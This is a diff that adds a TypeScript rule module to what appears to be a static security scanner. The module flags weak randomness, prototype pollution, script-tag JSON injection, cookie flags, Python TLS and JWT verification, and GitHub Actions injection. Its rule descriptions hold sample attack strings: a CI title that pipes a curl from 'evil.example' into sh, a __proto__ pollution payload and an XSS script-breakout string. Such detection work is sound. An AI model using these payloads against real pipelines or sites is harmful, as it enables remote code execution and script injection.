@@ -1,0 +1,298 @@
+import type { AstNode } from './astParser';
+import { walkAst } from './astParser';
+import type { RawDetection } from './layer1ConfigSecrets';
+import { getRulePerspectives } from './threatMappingRegistry';
+
+type RuleBody = Omit<RawDetection, 'ruleId' | 'engine' | 'file' | 'line' | 'column' | 'evidence' | 'perspectives' | 'sinkKey'>;
+
+function rule(r: {
+  family: string; title: string; description: string; category: string; cwe: string; owasp: string;
+  severity: RawDetection['severity']; impact: string; attack: string; fix: string; example: string; verify: string;
+}): RuleBody {
+  return {
+    vulnFamily: r.family,
+    title: r.title,
+    description: r.description,
+    vulnerabilityCategory: r.category,
+    cweId: r.cwe,
+    owaspCategory: r.owasp,
+    severity: r.severity,
+    confidence: 'High',
+    verificationStatus: 'Strong Evidence',
+    verificationRationale: `Deterministic static match: ${r.description}`,
+    userFriendlyExplanation: r.description,
+    technicalExplanation: r.description,
+    attackScenario: r.attack,
+    potentialImpact: r.impact,
+    recommendedRemediation: r.fix,
+    remediationExample: { beforeLabel: 'Suggested fix', afterCode: r.example },
+    verificationMethod: r.verify,
+    references: [{ standard: 'CWE', id: r.cwe, label: r.title }],
+    affectedComponents: [r.category],
+  };
+}
+
+const RULES = {
+  'BE-INSECURE-RANDOM': rule({
+    family: 'insecure-randomness', title: 'Security Token Generated With Math.random()',
+    description: 'A token, secret or one-time code is derived from Math.random(), which is not cryptographically secure.',
+    category: 'Cryptographic Weakness', cwe: 'CWE-338', owasp: 'A02:2021 Cryptographic Failures', severity: 'High',
+    attack: 'An attacker observes several generated values, recovers the PRNG state and predicts other users’ tokens.',
+    impact: 'Account takeover through predictable tokens.',
+    fix: 'Generate security values with crypto.randomBytes(), crypto.randomUUID() or crypto.randomInt().',
+    example: "const token = crypto.randomBytes(32).toString('hex');",
+    verify: 'Confirm every token, code and secret comes from the crypto module.',
+  }),
+  'BE-PROTOTYPE-POLLUTION': rule({
+    family: 'prototype-pollution', title: 'Recursive Merge Without Prototype Key Guard',
+    description: 'A recursive for-in / Object.keys merge writes dynamic keys without rejecting __proto__ or constructor.',
+    category: 'Prototype Pollution', cwe: 'CWE-1321', owasp: 'A08:2021 Software and Data Integrity Failures', severity: 'High',
+    attack: 'An attacker sends {"__proto__":{"isAdmin":true}} and the merge writes onto Object.prototype.',
+    impact: 'Authorization bypass, denial of service or code execution through polluted defaults.',
+    fix: 'Skip the __proto__, constructor and prototype keys before recursing or assigning.',
+    example: "if (key === '__proto__' || key === 'constructor' || key === 'prototype') continue;",
+    verify: 'Merge a JSON.parse’d __proto__ payload and confirm ({}).polluted stays undefined.',
+  }),
+  'BE-SCRIPT-JSON-INJECTION': rule({
+    family: 'script-json-injection', title: 'Unescaped JSON.stringify() Inside <script> Tag',
+    description: 'JSON.stringify() output is interpolated into an inline script without escaping "<".',
+    category: 'Cross-Site Scripting (XSS)', cwe: 'CWE-79', owasp: 'A03:2021 Injection', severity: 'High',
+    attack: 'A stored value containing </script><script>alert(1)</script> closes the tag and runs in visitors’ browsers.',
+    impact: 'Script execution in other users’ sessions.',
+    fix: 'Escape every "<" in the JSON (or use serialize-javascript) before embedding it in HTML.',
+    example: "JSON.stringify(data).replace(/</g, '\\u003c')",
+    verify: 'Render a value containing </script> and confirm it stays inside the JSON string.',
+  }),
+  'BE-INSECURE-COOKIE': rule({
+    family: 'insecure-cookie-flags', title: 'Session Cookie Issued Without Security Attributes',
+    description: 'A session or token cookie is set with no options, so HttpOnly and Secure are both off.',
+    category: 'Session Management Misconfiguration', cwe: 'CWE-614', owasp: 'A05:2021 Security Misconfiguration', severity: 'Medium',
+    attack: 'An XSS script or network eavesdropper reads the session cookie and reuses it.',
+    impact: 'Session theft and user impersonation.',
+    fix: 'Pass { httpOnly: true, secure: true, sameSite: "lax" } to res.cookie().',
+    example: "res.cookie('session', value, { httpOnly: true, secure: true, sameSite: 'lax' });",
+    verify: 'Inspect Set-Cookie for HttpOnly, Secure and SameSite.',
+  }),
+  'PY-TLS-DISABLED': rule({
+    family: 'tls-verification-disabled', title: 'Python TLS Certificate Verification Disabled',
+    description: 'An HTTP client or SSL context disables certificate verification.',
+    category: 'Transport Security Misconfiguration', cwe: 'CWE-295', owasp: 'A02:2021 Cryptographic Failures', severity: 'High',
+    attack: 'A network attacker presents a self-signed certificate and reads or alters the traffic.',
+    impact: 'Credential interception and tampered responses.',
+    fix: 'Keep verification on; for an internal CA pass verify="/path/to/ca.pem".',
+    example: 'requests.get(url, verify=True)',
+    verify: 'Point the client at a self-signed host and confirm the request fails.',
+  }),
+  'PY-WEAK-HASH': rule({
+    family: 'weak-password-hash', title: 'Password Hashed With MD5 / SHA-1',
+    description: 'A password is hashed with a fast, broken digest from hashlib.',
+    category: 'Cryptographic Weakness', cwe: 'CWE-916', owasp: 'A02:2021 Cryptographic Failures', severity: 'Critical',
+    attack: 'After a database leak the digests are cracked offline on GPUs.',
+    impact: 'Mass account compromise.',
+    fix: 'Use hashlib.scrypt, bcrypt or argon2 with a per-user salt.',
+    example: 'salt = os.urandom(16)\ndigest = hashlib.scrypt(password.encode(), salt=salt, n=2**14, r=8, p=1)',
+    verify: 'Confirm stored hashes are salted adaptive hashes.',
+  }),
+  'PY-INSECURE-RANDOM': rule({
+    family: 'insecure-randomness', title: 'Security Token Generated With the random Module',
+    description: 'A token, secret or one-time code is derived from the predictable random module.',
+    category: 'Cryptographic Weakness', cwe: 'CWE-338', owasp: 'A02:2021 Cryptographic Failures', severity: 'High',
+    attack: 'An attacker recovers the Mersenne Twister state and predicts other tokens.',
+    impact: 'Account takeover through predictable tokens.',
+    fix: 'Use the secrets module.',
+    example: 'token = secrets.token_urlsafe(32)',
+    verify: 'Confirm every security value comes from secrets or os.urandom.',
+  }),
+  'PY-JWT-UNVERIFIED': rule({
+    family: 'weak-jwt-verification', title: 'JWT Signature Verification Disabled',
+    description: 'jwt.decode() disables signature verification or permits the "none" algorithm.',
+    category: 'Broken Authentication', cwe: 'CWE-347', owasp: 'A07:2021 Identification and Authentication Failures', severity: 'Critical',
+    attack: 'An attacker forges a token with any identity or role.',
+    impact: 'Authentication bypass and privilege escalation.',
+    fix: 'Verify with the key and a fixed algorithm list.',
+    example: 'payload = jwt.decode(token, key, algorithms=["HS256"])',
+    verify: 'Send a token with a bad signature and confirm it is rejected.',
+  }),
+  'CI-GHA-SCRIPT-INJECTION': rule({
+    family: 'ci-script-injection', title: 'GitHub Actions Script Injection From Untrusted Event Field',
+    description: 'Attacker-controlled event text is expanded directly into a run or github-script block.',
+    category: 'CI/CD Pipeline Injection', cwe: 'CWE-94', owasp: 'A03:2021 Injection', severity: 'Critical',
+    attack: 'An issue or PR title such as "; curl evil.example | sh #" runs on the runner.',
+    impact: 'Theft of workflow secrets and repository write access.',
+    fix: 'Pass the value through env: and reference the shell variable in quotes.',
+    example: 'env:\n  TITLE: ${{ github.event.issue.title }}\nrun: echo "$TITLE"',
+    verify: 'Confirm no github.event expression remains inside run or script blocks.',
+  }),
+  'CI-GHA-PWN-REQUEST': rule({
+    family: 'ci-untrusted-checkout', title: 'pull_request_target Checks Out Untrusted PR Code',
+    description: 'A pull_request_target workflow checks out the pull request head while holding base-repository secrets.',
+    category: 'CI/CD Pipeline Injection', cwe: 'CWE-829', owasp: 'A08:2021 Software and Data Integrity Failures', severity: 'High',
+    attack: 'A fork PR changes a build script that the privileged workflow then executes.',
+    impact: 'Theft of repository secrets and write token.',
+    fix: 'Use the pull_request trigger to build PR code, or do not check out the PR head.',
+    example: 'on:\n  pull_request:',
+    verify: 'Confirm privileged workflows never execute code from the PR head.',
+  }),
+};
+
+export type ExtendedRuleId = keyof typeof RULES;
+
+export function extendedFinding(ruleId: ExtendedRuleId, line: number) {
+  return {
+    ...RULES[ruleId],
+    ruleId,
+    sinkKey: `${ruleId}:line:${line}`,
+    perspectives: getRulePerspectives(ruleId),
+  };
+}
+
+// --- JavaScript / TypeScript (AST) ---
+
+const SECRET_NAME = /(?:token|secret|password|passwd|otp|nonce|salt|sessionid|apikey|resetcode|csrf)$/i;
+const SESSION_COOKIE = /sess|token|auth|jwt|^sid$/i;
+
+const nameOf = (n: unknown): string => {
+  const node = n as AstNode | undefined;
+  if (!node) return '';
+  if (node.type === 'Identifier') return String(node.name);
+  if (node.type === 'StringLiteral') return String(node.value);
+  if (node.type === 'MemberExpression') return nameOf(node.property);
+  return '';
+};
+
+const textOf = (code: string, n: AstNode) => code.slice(Number(n.start), Number(n.end));
+
+function isUnguardedRecursiveMerge(code: string, fn: AstNode, fnName: string): boolean {
+  if (/__proto__|['"`](?:constructor|prototype)['"`]/.test(textOf(code, fn))) return false;
+  const params = ((fn.params as AstNode[] | undefined) || []).map(nameOf);
+  const loopKeys = new Set<string>();
+  const writtenKeys = new Set<string>();
+  let recurses = false;
+  const declared = (left: AstNode) =>
+    nameOf(left.type === 'VariableDeclaration' ? (left.declarations as AstNode[])[0]?.id : left);
+  walkAst(fn, (n) => {
+    if (n.type === 'ForInStatement' && params.includes(nameOf(n.right))) loopKeys.add(declared(n.left as AstNode));
+    if (n.type === 'CallExpression') {
+      const callee = n.callee as AstNode;
+      if (callee.type === 'Identifier' && callee.name === fnName) recurses = true;
+      // Object.keys(source).forEach((key) => ...)
+      const obj = callee.type === 'MemberExpression' ? (callee.object as AstNode) : undefined;
+      if (obj?.type === 'CallExpression' && /^Object\.keys\(/.test(textOf(code, obj))) {
+        const cb = (n.arguments as AstNode[])[0];
+        if (params.includes(nameOf((obj.arguments as AstNode[])[0]))) {
+          loopKeys.add(nameOf((cb?.params as AstNode[] | undefined)?.[0]));
+        }
+      }
+    }
+    if (n.type === 'ForOfStatement' && /^Object\.keys\(/.test(textOf(code, n.right as AstNode))) {
+      loopKeys.add(declared(n.left as AstNode));
+    }
+    if (n.type === 'AssignmentExpression') {
+      const left = n.left as AstNode;
+      if (left.type === 'MemberExpression' && left.computed) writtenKeys.add(nameOf(left.property));
+    }
+  });
+  return recurses && [...loopKeys].some((k) => k !== '' && writtenKeys.has(k));
+}
+
+export function findExtendedAstHits(ast: AstNode, code: string): { ruleId: ExtendedRuleId; node: AstNode }[] {
+  const hits: { ruleId: ExtendedRuleId; node: AstNode }[] = [];
+  walkAst(ast, (node) => {
+    const named =
+      node.type === 'VariableDeclarator' ? [node.id, node.init]
+        : node.type === 'AssignmentExpression' ? [node.left, node.right]
+          : node.type === 'ObjectProperty' ? [node.key, node.value]
+            : null;
+    if (named && named[1] && SECRET_NAME.test(nameOf(named[0]).replace(/_/g, ''))) {
+      const value = named[1] as AstNode;
+      // Objects and functions are skipped so only the value bound to this name is inspected.
+      if (!/Function|ObjectExpression/.test(value.type) && /\bMath\.random\(\)/.test(textOf(code, value))) {
+        hits.push({ ruleId: 'BE-INSECURE-RANDOM', node });
+      }
+    }
+
+    if (node.type === 'FunctionDeclaration' || node.type === 'VariableDeclarator') {
+      const fn = (node.type === 'FunctionDeclaration' ? node : node.init) as AstNode | undefined;
+      const fnName = nameOf(node.id);
+      if (fn && fnName && /Function/.test(fn.type) && isUnguardedRecursiveMerge(code, fn, fnName)) {
+        hits.push({ ruleId: 'BE-PROTOTYPE-POLLUTION', node });
+      }
+    }
+
+    if (node.type === 'TemplateLiteral') {
+      let before = '';
+      (node.expressions as AstNode[]).forEach((expr, i) => {
+        before += textOf(code, (node.quasis as AstNode[])[i]).toLowerCase();
+        const value = textOf(code, expr);
+        const inScript = before.lastIndexOf('<script') > before.lastIndexOf('</script');
+        if (inScript && /^JSON\.stringify\(/.test(value) && !/\.replace(?:All)?\(/.test(value)) {
+          hits.push({ ruleId: 'BE-SCRIPT-JSON-INJECTION', node: expr });
+        }
+      });
+    }
+
+    if (node.type === 'CallExpression') {
+      const callee = node.callee as AstNode;
+      const args = node.arguments as AstNode[];
+      if (
+        callee.type === 'MemberExpression' && nameOf(callee.property) === 'cookie' &&
+        /^(?:res|response|reply)$/.test(nameOf(callee.object)) &&
+        args.length === 2 && args[0].type === 'StringLiteral' && SESSION_COOKIE.test(String(args[0].value)) &&
+        !/csrf|xsrf/i.test(String(args[0].value))
+      ) {
+        hits.push({ ruleId: 'BE-INSECURE-COOKIE', node });
+      }
+    }
+  });
+  return hits;
+}
+
+// --- Python and GitHub Actions (line based) ---
+
+const UNTRUSTED_EVENT =
+  /\$\{\{\s*(?:github\.head_ref\b|github\.event\.(?:issue|pull_request|comment|review|review_comment|discussion|head_commit|commits|pages)\b[^}]*\.(?:title|body|ref|label|message|name|email|page_name)\b)/;
+
+export function findExtendedTextHits(path: string, lines: string[]): { ruleId: ExtendedRuleId; line: number }[] {
+  const hits: { ruleId: ExtendedRuleId; line: number }[] = [];
+  const add = (ruleId: ExtendedRuleId, idx: number) => hits.push({ ruleId, line: idx + 1 });
+  const lower = path.toLowerCase().replace(/\\/g, '/');
+
+  if (/(?:^|\/)\.github\/workflows\/[^/]+\.ya?ml$/.test(lower)) {
+    const privileged = lines.some((l) => !/^\s*#/.test(l) && /\bpull_request_target\b/.test(l));
+    let blockIndent = -1;
+    lines.forEach((l, i) => {
+      if (/^\s*#/.test(l)) return;
+      if (blockIndent >= 0 && l.trim() && l.search(/\S/) <= blockIndent) blockIndent = -1;
+      const key = /^(\s*(?:-\s+)?)(?:run|script):\s*(.*)$/.exec(l);
+      if (key && /^[|>]/.test(key[2])) blockIndent = key[1].length;
+      else if ((key || blockIndent >= 0) && UNTRUSTED_EVENT.test(l)) add('CI-GHA-SCRIPT-INJECTION', i);
+      if (privileged && /^\s*ref:.*(?:github\.event\.pull_request\.head\.(?:sha|ref)|github\.head_ref)/.test(l)) {
+        add('CI-GHA-PWN-REQUEST', i);
+      }
+    });
+    return hits;
+  }
+
+  if (!lower.endsWith('.py')) return hits;
+  const code = lines.join('\n');
+  const usesHttp = /^\s*(?:import|from)\s+(?:requests|httpx)\b/m.test(code);
+  const usesJwt = /^\s*(?:import|from)\s+(?:jwt|jose)\b/m.test(code);
+  lines.forEach((l, i) => {
+    if (/^\s*#/.test(l)) return;
+    if (
+      /\bssl\._create_unverified_context\b|\bcert_reqs\s*=\s*ssl\.CERT_NONE\b/.test(l) ||
+      (usesHttp && /(?:\b(?:requests|httpx|session|client)\.\w+\(.*\bverify\s*=\s*False\b|^\s*verify\s*=\s*False\s*[,)])/i.test(l))
+    ) add('PY-TLS-DISABLED', i);
+    if (/\bhashlib\.(?:md5|sha1)\([^)]*(?:passw|pwd)/i.test(l)) add('PY-WEAK-HASH', i);
+    const assigned = /^\s*(?:self\.)?(\w+)\s*=(?!=)(.*)$/.exec(l);
+    if (
+      assigned && SECRET_NAME.test(assigned[1].replace(/_/g, '')) &&
+      /(?<![\w.])random\.(?:random|randint|randrange|choice|choices|getrandbits)\(/.test(assigned[2])
+    ) add('PY-INSECURE-RANDOM', i);
+    if (
+      usesJwt &&
+      /verify_signature['"]\s*:\s*False|jwt\.decode\(.*(?:\bverify\s*=\s*False|algorithms\s*=\s*\[[^\]]*['"]none['"])/i.test(l)
+    ) add('PY-JWT-UNVERIFIED', i);
+  });
+  return hits;
+}
